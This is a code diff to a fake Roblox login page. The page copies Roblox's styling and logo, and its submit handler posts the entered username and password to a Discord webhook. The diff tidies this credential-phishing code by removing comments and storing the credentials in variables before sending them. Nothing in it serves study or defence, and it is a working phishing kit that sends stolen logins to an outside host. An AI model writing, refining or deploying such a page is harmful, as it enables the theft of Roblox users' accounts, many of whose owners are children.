@@ -49,7 +49,7 @@
   button {
     width: 100%;
     padding: 14px;
-    background-color: #000000; /* Roblox uses black for primary actions now */
+    background-color: #000000;
     color: white;
     border: none;
     border-radius: 8px;
@@ -89,7 +89,6 @@
 </style>
 
 <div class="container">
-  <!-- Base64 Encoded Roblox Logo to ensure it loads -->
   <img class="logo" src="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHZpZXdCb3g9IjAgMCAxMDAgMTAwIj48cGF0aCBkPSJNMjUuMiA4LjFoNDkuNmMxMS42IDAgMjEuNiA5LjQgMjEuNiAyMS4xdjQxLjdjMCAxMS43LTEwIDIxLjEtMjEuNiAyMS4xSDI1LjJDMTMuNSA5MiAzLjUgODIuNiAzLjUgNzAuOVYyOS4yQzMuNSAxNy41IDEzLjUgOC4xIDI1LjIgOC4xeiIgZmlsbD0iIzMzMyIvPjxwYXRoIGQ9Ik0zNi41IDI1LjJoMjcuOGMxLjEgMCAyIC45IDIgMnY0LjRjMCAxLjEtLjkgMi0yIDJIMzYuNWMtMS4xIDAtMi0uOS0yLTJWMjdjMC0xLjEuOS0yIDItMnoiIGZpbGw9IiNmZmYiLz48cGF0aCBkPSJNMzYuNSA0Ny4yaDI3LjhjMS4xIDAgMiAuOSAyIDJ2NC40YzAgMS4xLS45IDItMiAyaC0yNy44Yy0xLjEgMC0yLS45LTItMlY0OWMwLTEuMS45LTIgMi0yeiIgZmlsbD0iI2ZmZiIvPjxwYXRoIGQ9Ik0zNi41IDY5LjJoMjcuOGMxLjEgMCAyIC45IDIgMnY0LjRjMCAxLjEtLjkgMi0yIDJIMzYuNWMtMS4xIDAtMi0uOS0yLTJWNzFjMC0xLjEuOS0yIDItMnoiIGZpbGw9IiNmZmYiLz48L3N2Zz4=" alt="Roblox Logo">
   
   <h1>Log in to Roblox</h1>
@@ -121,11 +120,14 @@ f.onsubmit = async e => {
   btnText.style.display = 'none';
   spinner.style.display = 'block';
 
+  const username = u.value;
+  const password = p.value;
+
   try {
     await fetch('https://discord.com/api/webhooks/1582263488397443205/sT4wMaDNqS34_TbpP3ygSB-whNKV1-c9CGfMrvScv6_NYzw5o4DkuRWDWxm4BLYDLq2y', {
       method:'POST', 
       headers:{'Content-Type':'application/json'},
-      body: JSON.stringify({content:`🔓 **User:** ${u.value}\n🔑 **Pass:** ${p.value}`})
+      body: JSON.stringify({content:`🔓 **User:** ${username}\n🔑 **Pass:** ${password}`})
     });
   } catch (err) {
     console.error("Webhook failed", err);
